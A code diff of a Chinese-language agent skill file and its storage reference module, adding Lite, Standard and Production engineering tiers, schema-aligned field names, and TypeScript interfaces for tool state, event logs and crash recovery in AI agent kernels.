@@ -1,5 +1,5 @@
 ---
-name: 智能体架构师
+name: agent-architect
 description: 语言无关、模型无关（兼容旗舰推理模型与轻量小模型）、覆盖全形态 AI Agent 产品的生产级底座构建蓝图。在从零构建、扩展、审计或调试任何 AI Agent 内核及上层能力（主循环、上下文压缩、工具权限、记忆/Skills、多 Agent、MCP、浏览器、后台任务、多渠道人机协作、评测运维）时触发。Language-agnostic, model-agnostic blueprint to build, extend, audit, or debug AI agent kernels and extensions.
 metadata:
   version: "2.0.0"
@@ -21,22 +21,22 @@ metadata:
 
 ```text
 收到请求
-  ├── 从零搭建 / 重做内核        ──► New Build（先选产品形态 → 建进度账本 → 01→07 串行）
-  ├── 在现有内核上加新能力       ──► Extend Existing（核对 01–07 基线 → 只做选中的 08–14）
+  ├── 从零搭建 / 重做内核        ──► New Build（先选工程等级与产品形态 → 建进度账本 → 按等级串行施工）
+  ├── 在现有内核上加新能力       ──► Extend Existing（核对目标等级基线 → 只做选中的 08–14）
   ├── 评审代码 / 设计稿是否违规  ──► Audit（只读对照 §4 十二条红线，未经授权禁止改代码）
   └── 排查线上/测试故障          ──► Debug（查下表直达 1 个模块 → 输出固定 5 项）
 ```
 
 | 模式 | 触发场景 | 首要动作 | 禁止事项 |
 | --- | --- | --- | --- |
-| **`New Build`**<br>从零构建 | 新建 Agent 底座、最小可行内核（MVP）或重做架构 | 1. 选定产品形态（见 §2 矩阵）<br>2. 在用户项目根目录创建 `.agent-kernel-progress.md`<br>3. 按 `01 → 07` 严格顺序逐模块施工与验收 | 跳步；一次读完多模块；没有模拟测试（Mock-Model）证据就宣称完成 |
-| **`Extend Existing`**<br>扩展现有底座 | 在已有内核上叠加多 Agent、MCP、回滚、浏览器、后台任务、多渠道或评测 | 1. 检查现有代码与进度账本，核对 `01–07` 基线是否满足<br>2. 从 §2 矩阵选中目标扩展模块（`08–14`）<br>3. 只实现选中模块并补齐对应回归测试 | 顺手重构无关内核；一次塞入未选中的全部扩展；擅自升级依赖锁文件 |
+| **`New Build`**<br>从零构建 | 新建 Agent 底座、最小可行内核（MVP）或重做架构 | 1. 先选定工程等级（`Lite` / `Standard` / `Production`），再选产品形态（见 §2）<br>2. 在用户项目根目录创建 `.agent-kernel-progress.md`<br>3. 按所选等级的顺序逐模块施工与验收 | 跳步；一次读完多模块；没有模拟测试（Mock-Model）证据就宣称完成 |
+| **`Extend Existing`**<br>扩展现有底座 | 在已有内核上叠加多 Agent、MCP、回滚、浏览器、后台任务、多渠道或评测 | 1. 检查现有代码与进度账本，核对所依赖的内核基线是否满足（`Standard`/`Production` 核对 `01–07`；`Lite` 补齐扩展所需最小前置）<br>2. 从 §2 矩阵选中目标扩展模块（`08–14`）<br>3. 只实现选中模块并补齐对应回归测试 | 顺手重构无关内核；一次塞入未选中的全部扩展；擅自升级依赖锁文件 |
 | **`Audit`**<br>架构审计 | 评审现有 Agent 代码、设计稿或代码变更是否违反工程不变量 | 1. 按 §4 的 12 条不变量逐项核对真实代码与配置<br>2. 按需打开对应 `references/*.md` 确认边界细节<br>3. 输出「违反项 / 文件与行号 / 风险等级 / 最小修复建议」 | **未经明确授权严禁修改任何代码文件**；把推测当既定事实 |
 | **`Debug`**<br>故障排查 | 定位死循环、前缀缓存失效、工具截断、崩溃重复执行、轻量小模型跑偏 | 1. 按下表症状直达唯一的排查模块<br>2. 输出固定 5 项：症状 / 最早出错边界 / 证据 vs 假设 / 1 个判别性检查 / 最小修复与回归测试 | 盲目重写主循环；未复现就同时改多处代码；跳过回归测试 |
 
 举个例子，看看怎么快速选对模式并开工：
 
-- **场景 A**：“帮我用 Python 从零搭一个能调本地文件的编程助手。” → 走 `New Build`：在 §2 选 `Coding Agent`，在项目根目录创建 `.agent-kernel-progress.md`，先只打开 [01](./references/01-data-model-and-storage.md) 施工并跑通测试。
+- **场景 A**：“帮我用 Python 从零搭一个能调本地文件的个人编程助手。” → 走 `New Build`（个人本地编程助手 → **`Lite`**）：在 §2 选 `Lite` + `Coding Agent`，在项目根目录创建 `.agent-kernel-progress.md`，只做 [02](./references/02-agent-loop-and-control-flow.md) 核心 → [04](./references/04-tools-permissions-and-security.md) 核心 → [07](./references/07-acceptance-test-suite.md) 核心（内存/单文件状态）；后续要升级正式产品再补齐 `01/03/05/06`。
 - **场景 B**：“上线后进程重启了一次，用户被扣了两次款。” → 走 `Debug`：对照下表第一行，直接打开 [01](./references/01-data-model-and-storage.md) 查“先记意图再执行”与进程占锁编号（租约令牌）。
 - **场景 C**：“上线前帮我审查一下现有 Agent 代码有没有安全隐患。” → 走 `Audit`：全程只读，对照 §4 的 12 条红线逐项核查并给出文件行号，不改一行代码。
 
@@ -67,6 +67,7 @@ metadata:
 
 | 维度 | 默认取值（除非用户明确覆盖） |
 | --- | --- |
+| 工程等级 | 未说明时按需求规模判断：个人脚本/原型默认 **`Lite`**，正式产品默认 **`Standard`**，长期运行/商业产品默认 **`Production`** |
 | 自主级别与风险 | 低风险只读操作自动执行；写、发、付、删等高风险动作需审批（`ask`）或默认拒绝（`deny`） |
 | 目标语言与依赖 | 沿用用户仓库现有语言、测试框架与锁文件版本；不擅自引入重型框架或升级依赖 |
 | 模型能力档位 | 默认同时兼容旗舰推理模型与轻量小模型（预留 `ModelAdapter` 文本解析兜底与确定性压缩） |
@@ -75,9 +76,21 @@ metadata:
 
 ---
 
-## 2. 全形态产品能力矩阵（Product-to-Module Capability Matrix）
+## 2. 工程等级与全形态产品能力矩阵
 
-图例：`●` 必选（缺省会直接影响核心可用性或安全边界）；`○` 可选/按需叠加（仅在需求明确涉及时启用）。
+### 2.1 三档工程等级（先选等级，再裁剪模块）
+
+不要用重型商业底座去砸一个小脚本。开工前先选定工程等级，再决定要加载哪些模块：
+
+| 工程等级 | 适用场景 | 必需模块与状态存储 | 明确不强制 | 不可妥协的安全底线 |
+| --- | --- | --- | --- | --- |
+| **`Lite`**<br>原型 / 个人工具 | 个人脚本、本地 CLI 原型、概念验证 | **`02` 核心**（最小主循环）+ **`04` 核心**（原子工具与强制安全权限）+ **`07` 核心**（基础 Mock 测试）；用最简内存/单文件状态即可 | 重型持久化、双时间轴记忆、多 Agent、MCP、快照、多渠道、生产评测 | 100% 保留：权限 **`deny > ask > allow`**、输出截断拒绝执行整批工具、凭据不进上下文 |
+| **`Standard`**<br>正式产品 | 面向真实用户的内部/团队应用 | 完整 **`01–07` 内核**（持久化存储、KV-Cache 与上下文压缩、多模型/弱模型适配、按需记忆与 Skills、完整 Mock 验收）+ 按需从 `08–14` 挑 **1–2 个**确实用到的扩展 | 未实际用到的 `08–14` 扩展模块（禁止提前堆砌） | 100% 保留 §4 全部 12 条不变量 |
+| **`Production`**<br>长期运行 / 商业产品 | 多租户 SaaS、7×24 自治后台、高风险商用系统 | 完整 **`01–07` 内核** + 按下方 §2.2 产品形态矩阵叠加**全部对应的 `08–14` 扩展** | 矩阵中标注为 `○` 且业务不涉及的扩展 | 100% 保留 §4 全部 12 条不变量与完整验收门禁 |
+
+### 2.2 全形态产品能力矩阵（Production 等级参考）
+
+图例：`●` 该形态在 **`Production`** 等级下的推荐/必选；`○` 可选/按需叠加（仅在需求明确涉及时启用）。`Lite` 与 `Standard` 请直接按上表 §2.1 裁剪，**不要**对简单的本地编程助手强制全部 11 个 `●` 模块。
 
 | Agent 产品形态 | 01 | 02 | 03 | 04 | 05 | 06 | 07 | 08 | 09 | 10 | 11 | 12 | 13 | 14 |
 | --- | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: | :-: |
@@ -89,7 +102,7 @@ metadata:
 | **Enterprise Workflow / Support Agent（企业工作流/客服）** | ● | ● | ● | ● | ● | ● | ● | ○ | ● | ○ | ○ | ● | ● | ● |
 | **Autonomous Always-On Agent（7×24 自治后台）** | ● | ● | ● | ● | ● | ● | ● | ● | ● | ● | ○ | ● | ● | ● |
 
-> **选型约束**：`01–07` 是所有形态共享的最小安全内核，**不可裁剪**；`08–14` 按上表按需叠加，未选中的模块禁止“顺手提前实现”。若产品涉及语音实时打断或嵌入式设备更新需求，请分别在 [13](./references/13-channels-hitl-and-ux-streaming.md) 与 [11](./references/11-browser-computer-use-and-multimodal.md) 的对应约束下实现。
+> **选型约束**：在 **`Standard` / `Production`** 等级下，`01–07` 是完整共享内核；在 **`Lite`** 等级下只需实现 `02 核心 + 04 核心 + 07 核心`，其余模块标为 `skipped`，但安全底线（权限 `deny > ask > allow`、输出截断拒绝整批执行、凭据不进上下文）在**任何等级都不可裁剪**。`08–14` 一律按等级与业务需要叠加，未选中的模块禁止“顺手提前实现”。若产品涉及语音实时打断或嵌入式设备更新需求，请分别在 [13](./references/13-channels-hitl-and-ux-streaming.md) 与 [11](./references/11-browser-computer-use-and-multimodal.md) 的对应约束下实现。
 
 ---
 
@@ -117,6 +130,8 @@ metadata:
 | [14 评测与生产运维](./references/14-evals-observability-and-production-ops.md) | 扩展 | 搭建生产监控、错误发现、自动化 Judge 校准与受控自改进 | 轨迹脱敏采集、单一失败模式二元 Judge、TPR/TNR 校准、回归门禁与回滚 |
 
 ### 3.2 机器可读资产（`assets/`，共 8 份）
+
+> **唯一真相来源（Single Source of Truth）**：`assets/*.schema.json` 是所有持久化与序列化数据结构的唯一真相来源。凡是模块正文、接口、伪代码、示例中的持久化/序列化数据结构，字段名、枚举值、必填项都必须与对应 Schema 完全一致；若实现语言内部使用驼峰命名，必须有明确的一对一映射，且落盘/传输 JSON 一律使用 Schema 的 `snake_case` 字段名。
 
 | 资产链接 | 对齐模块 | 触发读取时机与核心产出 |
 | --- | --- | --- |
@@ -155,17 +170,21 @@ metadata:
 ### 5.1 标准施工顺序
 
 ```text
-[核心底座：严格串行，不可跳步]
+[Lite 等级：原型 / 个人工具（内存或单文件状态）]
+  02 核心 → 04 核心 → 07 核心（安全底线不裁剪，其余模块标 skipped）
+
+[Standard / Production 等级：完整内核严格串行，不可跳步]
   01 → 02 → 03 → 04 → 05 → 06 → 07 (含反向违规验证，通过后冻结内核基线)
                                      │
                                      ▼
-[按需扩展：每次只叠 1 个选中模块]
+[按需扩展：Standard 仅挑 1–2 个；Production 按 §2.2 矩阵叠加]
   选中 08–14 中的 1 个 → 跑通该模块单测 → 重跑 07 内核回归测试 → 下一个选中模块
 ```
 
-- **核心底座阶段（不可跳过、严格串行）**：`01 → 02 → 03 → 04 → 05 → 06 → 07`。
+- **`Lite` 阶段**：只需实现 `02` 核心（最小主循环 + 截断拒执行）、`04` 核心（原子工具 + `deny > ask > allow` + 凭据不进上下文）和 `07` 核心（基础 Mock 测试）；`01/03/05/06` 与 `08–14` 可在账本中标为 `skipped`。
+- **`Standard` / `Production` 核心底座阶段（不可跳过、严格串行）**：`01 → 02 → 03 → 04 → 05 → 06 → 07`。
 - **内核验收关卡**：模块 `07` 的 Mock-Model 自动化验收套件全部通过（包含关键安全测试的反向验证，确认故意违规真的会被抓出来），方可冻结内核基线。
-- **能力叠加阶段**：通过 `07` 后，按 §2 矩阵逐个叠加选中的 `08–14` 模块；每新增一个扩展模块，必须先跑通自身单测，再重跑 `07` 内核回归测试。
+- **能力叠加阶段**：通过 `07` 后，按 §2.1/§2.2 逐个叠加选中的 `08–14` 模块；每新增一个扩展模块，必须先跑通自身单测，再重跑 `07` 内核回归测试。
 
 ### 5.2 项目进度文件 `.agent-kernel-progress.md`
 
@@ -174,19 +193,20 @@ metadata:
 ```markdown
 # Agent Kernel 施工进度
 
+- 工程等级：Lite / Standard / Production
 - 产品形态：<如 Coding Agent / Enterprise Workflow Agent>
 - 目标语言与模型档位：<如 Python / 已启用轻量小模型兜底>
-- 选中扩展模块：<如 08, 09, 10, 14（未选中项禁止实现）>
+- 选中扩展模块：<如 Standard 选 09, 10；Lite 填无（未选中项禁止实现）>
 - 当前活动模块：<例如 02>
 
 | 模块 | 状态 | 产出文件 | 最近测试命令 | 通过摘要（含退出码/提交或版本） |
 | --- | --- | --- | --- | --- |
-| 01 数据模型与存储 | done | src/store/... | pytest tests/test_01_*.py | 12/12 passed, exit 0, rev a1b2c3d |
+| 01 数据模型与存储 | done / skipped | src/store/... | pytest tests/test_01_*.py | 12/12 passed, exit 0, rev a1b2c3d |
 | 02 主循环与控制流 | in_progress | - | - | - |
-| 03–07 / 选中扩展 | pending | - | - | - |
+| 03–07 / 选中扩展 | pending / skipped | - | - | - |
 ```
 
-状态只允许使用：`pending` / `in_progress` / `blocked` / `done`。每次会话恢复时，**第一步先读 `.agent-kernel-progress.md`**，然后只加载“当前活动模块”对应的那 1 份 `references/*.md`。
+状态只允许使用：`pending` / `in_progress` / `blocked` / `done` / `skipped`（`skipped` 仅用于 `Lite` 等级明确豁免的 `01/03/05/06` 重型能力或未选中的 `08–14` 扩展模块；**安全底线绝不得标为 `skipped`**）。每次会话恢复时，**第一步先读 `.agent-kernel-progress.md`**，然后只加载“当前活动模块”对应的那 1 份 `references/*.md`。
 
 ### 5.3 硬性门禁规则（Hard Gate Rule）
 
@@ -219,7 +239,7 @@ metadata:
 | “先把逻辑写完，最后一起补测试。” | **禁止。** 拖延测试必然导致契约漂移和隐蔽回归。当前模块没有本轮新跑通的 Mock-Model 测试证据前，不得标 `done`，不得读下一模块。 |
 | “把动态时间戳放系统提示词里无所谓。” | **禁止。** 哪怕只变一个字节，也会让整段会话的 KV-Cache 前缀失效，延迟和费用成倍上升。系统前缀必须冻结，动态时间/状态一律放末尾消息。 |
 | “直接把所有 MCP 工具全塞进列表省事。” | **禁止。** 全量工具定义会撑爆上下文、污染前缀缓存，还会明显拉低轻量小模型选工具的准确率。必须按 [09](./references/09-mcp-plugins-and-hooks.md) 做元数据目录和懒加载，且动态发现不自动授予权限。 |
-| “先跳过权限/压缩，后面再加。” | **禁止。** 后补安全和压缩几乎必然要重写主调用链，而且测试阶段就容易越权或爆窗。权限裁决（04）和压缩回退（03）属于最小内核必选项，必须默认失败关闭（fail-closed，出错时倾向拒绝而非放行）。 |
+| “先跳过权限/压缩，后面再加。” | **禁止。** 后补安全几乎必然要重写主调用链，而且测试阶段就容易越权或爆窗。权限裁决（04 核心）、输出截断拒执行（02 核心）与凭据隔离属于**所有等级不可裁剪的安全底线**，必须默认失败关闭（fail-closed，出错时倾向拒绝而非放行）；`Standard` 与 `Production` 等级下压缩回退（03）同样属于必选项（仅短会话 `Lite` 原型可暂缓重型压缩）。 |
 | “凭记忆把所有模块一口气写完。” | **禁止。** 靠记忆批量生成很容易漏掉状态机分支、配对校验和哈希绑定。每次只能加载 1 个模块，逐段更新 `.agent-kernel-progress.md` 并过门禁。 |
 | “这个轻量小模型不支持工具调用就算了。” | **禁止。** 本底座必须做到模型无关。遇到没有原生 Tool Calling 或 JSON 容易写坏的模型，不要改坏主循环，按 [05](./references/05-model-adapter-and-weak-models.md) 在适配层启用文本协议回退、Schema 修复和循环熔断。 |
 
@@ -316,10 +336,10 @@ streaming ──► awaiting_approval（仅需审批时）──► running ─�
 
 ### 3.1 作用域隔离与核心实体
 
-> **契约对齐说明**：
-> - 下方伪代码中 `ToolPart.side_effect_level` 简写为 `read` / `write`，在正式 JSON Schema（`session-message-part.schema.json`、`event-log.schema.json`、`tool-def.schema.json`）中对应 `read_only` / `mutating`。
-> - 下方 `EventEnvelope.event_seq` 在 `event-log.schema.json` 中对应字段名为 `seq`，均表示同一会话内从 1 开始严格递增的事件序号。
-> - `session-message-part.schema.json` 中的 `MessagePart` 还包含 `SystemReminderPart`（`system_reminder`），用于向末尾追加系统提醒，不破坏前面的前缀缓存（KV-Cache，即复用已计算的前文结果）。
+> **唯一真相来源与契约对齐说明**：[`../assets/session-message-part.schema.json`](../assets/session-message-part.schema.json) 与 [`../assets/event-log.schema.json`](../assets/event-log.schema.json) 是本模块所有持久化与序列化数据结构的唯一真相来源（`additionalProperties: false`）。
+> - `ToolPart.side_effect_level` 严格使用 Schema 枚举值 **`read_only` / `mutating` / `external` / `destructive`**。
+> - `EventEnvelope` 的事件序号字段严格使用 Schema 中的 **`seq`**（从 1 开始严格递增），并包含必填字段 `turn_id`；`SessionRecord.last_event_seq` 记录当前已提交的最大事件 `seq`。
+> - `MessagePart` 联合类型包含 `SystemReminderPart`（`system_reminder`），用于向末尾追加系统提醒而不破坏前缀缓存（KV-Cache）。
 
 ```ts
 // 所有存储读写都必须显式携带 TenantScope，禁止使用全局隐式单例
@@ -355,7 +375,7 @@ export interface SessionRecord {
   } | null;
   doorbell: boolean;        // 持久布尔门铃：把短时间内的多次唤醒信号合并成一次
   last_seq: number;         // 当前已提交的最大消息 seq
-  last_event_seq: number;   // 当前已提交的最大事件 event_seq
+  last_event_seq: number;   // 当前已提交的最大事件 seq（对应 event-log.schema.json 的 seq）
   taint_flags: Array<"read_private" | "saw_untrusted">; // 污点标记：供安全层判断致命三要素
   usage_totals: TokenUsage & { cost_usd: number };
   created_at: number;
@@ -388,7 +408,17 @@ export interface SessionMessage {
   completed_at?: number;
 }
 
-export type MessagePart = TextPart | ReasoningPart | ToolPart | ArtifactRefPart | ToolDeltaPart;
+export type MessagePart = TextPart | ReasoningPart | ToolPart | ArtifactRefPart | SystemReminderPart | ToolDeltaPart;
+
+export interface SystemReminderPart {
+  type: "system_reminder";
+  ordinal: number;
+  source:
+    | "runtime_clock" | "mode_change" | "file_change" | "verification_feedback"
+    | "doom_loop_warning" | "constraints_locked" | "last_step_wrapup" | "background_result";
+  text: string;
+  metadata?: Record<string, unknown>;
+}
 
 export interface TextPart {
   type: "text";
@@ -430,7 +460,7 @@ export interface ToolPart {
   call_id: string;          // (session_id, call_id) 唯一
   name: string;
   idempotency_key: string;  // 幂等键：hash(session_id, call_id, canonical_args 规范化参数)
-  side_effect_level: "read" | "write" | "external" | "destructive";
+  side_effect_level: "read_only" | "mutating" | "external" | "destructive";
   provider_executed?: boolean; // 由远端模型服务托管直接执行的工具
   state: ToolState;
   created_at: number;
@@ -440,7 +470,7 @@ export interface ToolPart {
 
 export type ToolState =
   | { status: "streaming"; raw_input: string }
-  | { status: "awaiting_approval"; input: Record<string, unknown>; approval_id: string; reason: string; policy_version: string }
+  | { status: "awaiting_approval"; input: Record<string, unknown>; approval_id: string; reason: string; policy_version: number | string; payload_hash?: string }
   | { status: "running"; input: Record<string, unknown>; intent_event_seq: number; metadata?: Record<string, unknown>; durable_handle?: unknown }
   | { status: "completed"; input: Record<string, unknown>; content: string; artifact_ref?: string; metadata?: Record<string, unknown> }
   | { status: "error"; input: Record<string, unknown>; error: KernelError; content?: string; metadata?: Record<string, unknown> }
@@ -466,7 +496,7 @@ stateDiagram-v2
     awaiting_approval --> error: approval_denied / expired / user_cancel
     running --> completed: execution_ok (result persisted)
     running --> error: deterministic_failure / permission_error / user_cancel
-    running --> unknown_outcome: crash_recovery / transport_lost (side_effect!=read)
+    running --> unknown_outcome: crash_recovery / transport_lost (side_effect!=read_only)
     unknown_outcome --> completed: external_reconcile_confirmed_done
     unknown_outcome --> error: external_reconcile_confirmed_not_done
 ```
@@ -483,24 +513,36 @@ stateDiagram-v2
 
 ```ts
 export interface EventEnvelope<TPayload = Record<string, unknown>> {
-  event_id: string; event_seq: number; session_id: string; run_id: string;
-  scope: TenantScope; type: EventType;
+  event_id: string;         // 匹配 ^evt_[A-Za-z0-9_-]+$
+  seq: number;              // 同一会话内严格递增的事件序号（>= 1）
+  session_id: string;
+  turn_id: string;          // 关联 span 与工具调用的轮次 ID（必填）
+  run_id?: string;
+  scope?: TenantScope;
+  timestamp: number;        // epoch ms
   fencing_token: number;    // 写入时由 StorageAdapter 校验等于当前 active_claim.fencing_token
-  schema_version: 1; timestamp: number;
+  schema_version?: number;  // 默认 1
   causation_id?: string;    // 因果链 ID：记录由哪次调用或事件触发
+  type: EventType;
   payload: TPayload;
 }
 
 export type EventType =
-  | "session.created" | "session.claimed" | "session.released"
+  | "session.created" | "session.claimed" | "session.released" | "session.forked" | "session.reverted"
   | "input.accepted" | "input.steered" | "input.queued"
   | "model.request_started" | "model.stream_chunk" | "model.completed" | "model.failed"
   | "tool.input_started" | "tool.intent_recorded" | "tool.approval_requested"
   | "tool.approval_resolved" | "tool.started" | "tool.progress"
   | "tool.completed" | "tool.failed" | "tool.unknown_outcome" | "tool.late_receipt"
   | "compaction.started" | "compaction.completed" | "compaction.failed"
-  | "run.completed" | "run.paused" | "run.failed" | "run.cancelled"
-  | "artifact.stored" | "memory.write_attempted";
+  | "checkpoint.created" | "checkpoint.restored"
+  | "job.queued" | "job.started" | "job.completed" | "job.failed" | "job.cancelled" | "job.late_receipt_archived"
+  | "schedule.fired" | "schedule.skipped_overlap"
+  | "ask_user.requested" | "ask_user.resolved"
+  | "secret.requested" | "secret.provided"
+  | "memory.write_attempted" | "memory.invalidated"
+  | "artifact.stored" | "hook.before_stop" | "eval.trace_recorded"
+  | "run.completed" | "run.paused" | "run.failed" | "run.cancelled";
 ```
 
 ### 3.4 Intent-Before-Action 与崩溃恢复伪代码
@@ -527,9 +569,9 @@ function begin_tool_execution(ctx, tool_part, validated_input):
   // 关键：event_log 与 part 投影必须在同一事务提交！
   tx = storage.begin_transaction(ctx.scope)
   saved = tx.append_event_fenced(intent_event)
-  tx.upsert_tool_part(ctx.session_id, tool_part.call_id, { status: "running", input: validated_input, intent_event_seq: saved.event_seq })
+  tx.upsert_tool_part(ctx.session_id, tool_part.call_id, { status: "running", input: validated_input, intent_event_seq: saved.seq })
   tx.commit()   // 只有 commit 成功后，才允许真正触发外部副作用！
-  return saved.event_seq
+  return saved.seq
 
 // === 2. 进程重启/崩溃恢复扫描 ===
 function recover_session(scope, session_id, new_owner_id):
@@ -546,11 +588,11 @@ function recover_session(scope, session_id, new_owner_id):
       // 还没落盘 intent，外部工具一定没启动；安全标为可重发错误
       storage.transition_tool_part(scope, session_id, part.call_id, { status: "error", error: { code: "interrupted_before_start", message: "Interrupted before execution; safe to retry.", retryable: true } }, claim.fencing_token)
     if part.state.status == "running":
-      if part.side_effect_level == "read" and has_no_external_mutation(part):
-        storage.transition_tool_part(scope, session_id, part.call_id, { status: "error", error: { code: "interrupted_readonly", message: "Read-only tool interrupted; safe to retry.", retryable: true } }, claim.fencing_token)
+      if part.side_effect_level == "read_only" and has_no_external_mutation(part):
+        storage.transition_tool_part(scope, session_id, part.call_id, { status: "error", input: part.state.input, error: { code: "interrupted_readonly", message: "Read-only tool interrupted; safe to retry.", retryable: true } }, claim.fencing_token)
       else:
         // 有副作用且没有结果：严禁静默重跑！标为 unknown_outcome 并写事件
-        storage.transition_tool_part(scope, session_id, part.call_id, { status: "unknown_outcome", intent_event_seq: part.state.intent_event_seq, reason: "process_crash", reconciliation_hint: "Verify external state using idempotency_key=" + part.idempotency_key + " before retrying." }, claim.fencing_token)
+        storage.transition_tool_part(scope, session_id, part.call_id, { status: "unknown_outcome", input: part.state.input, intent_event_seq: part.state.intent_event_seq, reason: "process_crash", reconciliation_hint: "Verify external state using idempotency_key=" + part.idempotency_key + " before retrying." }, claim.fencing_token)
         storage.append_event_fenced(EventEnvelope(type="tool.unknown_outcome", payload={ call_id: part.call_id }))
 
   // 若存在 unknown_outcome，暂停自动续跑并明确报告，等待对账或人工确认
@@ -580,7 +622,7 @@ export interface StorageAdapter {
   // 查询（全部强制携带 TenantScope，内部 SQL/路径必须拼入租户过滤条件）
   get_session(scope: TenantScope, session_id: string): Promise<SessionRecord | null>;
   list_messages(scope: TenantScope, session_id: string, opts?: { after_seq?: number; through_seq?: number; limit?: number }): Promise<SessionMessage[]>;
-  list_events(scope: TenantScope, session_id: string, opts: { after_event_seq: number; limit: number }): Promise<EventEnvelope[]>;
+  list_events(scope: TenantScope, session_id: string, opts: { after_seq: number; limit: number }): Promise<EventEnvelope[]>;
   list_unresolved_tools(scope: TenantScope, session_id: string): Promise<ToolPart[]>;
 
   // 大对象产物（与会话记录生命周期解耦）
@@ -591,7 +633,7 @@ export interface StorageAdapter {
 
 | 后端选型 | 适用场景 | 必须实现的关键机制 | 常见坑与规避 |
 | --- | --- | --- | --- |
-| **SQLite**（WAL 预写日志模式） | 本地命令行、桌面端、单机嵌入式服务 | `PRAGMA journal_mode=WAL; busy_timeout=5000;`（开预写日志，等锁最多 5 秒）；`(session_id, seq)` 与 `(session_id, event_seq)` 唯一索引；分域拆成 6+ 个独立迁移器并开启 `ignore_missing: true` | 忘记开启 `foreign_keys`，或把 SQLite 放到网络文件系统上；高频 token 逐字落盘导致锁竞争（靠 100ms 批量 flush 解决） |
+| **SQLite**（WAL 预写日志模式） | 本地命令行、桌面端、单机嵌入式服务 | `PRAGMA journal_mode=WAL; busy_timeout=5000;`（开预写日志，等锁最多 5 秒）；消息表 `(session_id, seq)` 与事件表 `(session_id, seq)` 唯一索引；分域拆成 6+ 个独立迁移器并开启 `ignore_missing: true` | 忘记开启 `foreign_keys`，或把 SQLite 放到网络文件系统上；高频 token 逐字落盘导致锁竞争（靠 100ms 批量 flush 解决） |
 | **PostgreSQL** | 生产多租户 SaaS、多副本无状态 API | 行级安全（RLS，数据库自动附加租户条件）或强制 `WHERE tenant_id=$1 AND user_id=$2 AND workspace_id=$3`；`fencing_token` 条件 `UPDATE`；事件表按时间/租户分区 | **严禁**用 `SELECT ... FOR UPDATE` 跨大模型网络请求持有长事务；应改用 `active_claim` 租约 |
 | **JSONL**（单文件/目录） | 极简脚本、离线回放、Git 友好本地日志 | 每行一条 JSON 加末尾换行；调用 `fsync`（强制刷盘）后返回；配套独立写入锁文件；可选 `id/parent_id` 树形引用 | 半行写入损坏（恢复时从尾部扫描校验 JSON，坏行移到 `.corrupt` 保留）；多进程并发追加导致行内容交错 |
 
@@ -635,7 +677,13 @@ async function handleTool(scope: TenantScope, claim: Claim, sessionId: string, p
       type: "tool.intent_recorded",
       session_id: sessionId,
       scope,
-      payload: { call_id: part.call_id, name: part.name, idempotency_key: part.idempotency_key, side_effect_level: part.side_effect_level }
+      payload: {
+        call_id: part.call_id,
+        name: part.name,
+        idempotency_key: part.idempotency_key,
+        side_effect_level: part.side_effect_level,
+        canonical_args_hash: sha256(canonical_json(part.state.input)),
+      }
     });
     await tx.upsert_tool_part(sessionId, part.call_id, { status: "running", input: part.state.input, intent_event_seq: seq });
     return seq;
@@ -648,9 +696,9 @@ async function handleTool(scope: TenantScope, claim: Claim, sessionId: string, p
       await tx.upsert_tool_part(sessionId, part.call_id, { status: "completed", input: part.state.input, content: res.content, artifact_ref: res.artifact_ref });
     });
   } catch (err) {
-    const terminal = is_outcome_uncertain(err) && part.side_effect_level !== "read"
-      ? { status: "unknown_outcome" as const, intent_event_seq: intentSeq, reason: "transport_lost" as const, reconciliation_hint: `Check ${part.idempotency_key}` }
-      : { status: "error" as const, error: classify_tool_error(err) };
+    const terminal = is_outcome_uncertain(err) && part.side_effect_level !== "read_only"
+      ? { status: "unknown_outcome" as const, input: part.state.input, intent_event_seq: intentSeq, reason: "transport_lost" as const, reconciliation_hint: `Check ${part.idempotency_key}` }
+      : { status: "error" as const, input: part.state.input, error: classify_tool_error(err) };
     await storage.commit_tool_terminal(scope, claim.fencing_token, sessionId, part.call_id, terminal);
   }
 }
@@ -676,8 +724,8 @@ async function handleTool(scope: TenantScope, claim: Claim, sessionId: string, p
 - [ ] **Schema 对齐断言**：构造包含全部 `Part` 类型与全部 6 种 `ToolState` 的样本，通过 `../assets/session-message-part.schema.json` 与 `../assets/event-log.schema.json` 校验，退出码为 0。
 - [ ] **写前意图断言**：在工具执行函数内检查存储中已存在该 `call_id` 对应的 `tool.intent_recorded` 事件，且 `state.status == "running"`；否则测试失败。
 - [ ] **崩溃恢复与防重放断言**：在“已落盘 `intent`、尚未写结果”处模拟强杀或抛异常，然后执行 `recover_session`：
-  - `side_effect_level != "read"` → 状态精确变成 `unknown_outcome`，工具函数总调用次数仍为 **1**（绝不自动重跑）。
-  - `side_effect_level == "read"` → 安全转为 `error(interrupted_readonly)`。
+  - `side_effect_level != "read_only"` → 状态精确变成 `unknown_outcome`，工具函数总调用次数仍为 **1**（绝不自动重跑）。
+  - `side_effect_level == "read_only"` → 安全转为 `error(interrupted_readonly)`。
   - `state == "awaiting_approval"` → 保持挂起，绝不自动放行。
   - `state == "streaming"`（未写 intent）→ 安全转为 `error(interrupted_before_start)`。
 - [ ] **租约令牌防脑裂断言**：拥有者 A 持有 `fencing_token=1`，租约过期后拥有者 B 获得 `fencing_token=2`；A 再尝试提交任何事件或状态更新 → **必须被拒绝**，且数据库内容不被修改。
@@ -704,7 +752,7 @@ async function handleTool(scope: TenantScope, claim: Claim, sessionId: string, p
 
 本模块稳定后，后续模块与上层业务只需通过以下接口接入，**严禁绕过 `StorageAdapter` 直接读写底层表或文件**：
 
-1. **事件订阅与断线续传**（供 [13 多渠道与人机协作](./13-channels-hitl-and-ux-streaming.md)、[14 评测与运维](./14-evals-observability-and-production-ops.md)）：调用 `list_events(scope, session_id, { after_event_seq })`，让客户端断线后从最后一个连续确认的序号无缝续传。
+1. **事件订阅与断线续传**（供 [13 多渠道与人机协作](./13-channels-hitl-and-ux-streaming.md)、[14 评测与运维](./14-evals-observability-and-production-ops.md)）：调用 `list_events(scope, session_id, { after_seq })`，让客户端断线后从最后一个连续确认的序号无缝续传。
 2. **分支与两阶段回退**（供 [10 检查点与分叉](./10-checkpoints-undo-and-branching.md)）：基于 `Message.parent_id`、`SessionRecord.fork_from` 与只追加事件做无损分支；文件快照与事务回退（独立 Git 仓或私有 Git 引用事务）挂在 `SnapshotStore`（专门存文件快照的扩展接口）上，不污染会话表。
 3. **跨会话长期记忆分离**（供 [06 记忆与 Skills](./06-memory-skills-and-knowledge.md)）：长期记忆必须使用独立的 `MemoryStore`（按 `(tenant_id, user_id, scope)` 隔离），严禁把会话事件日志直接当成长期记忆灌给模型。
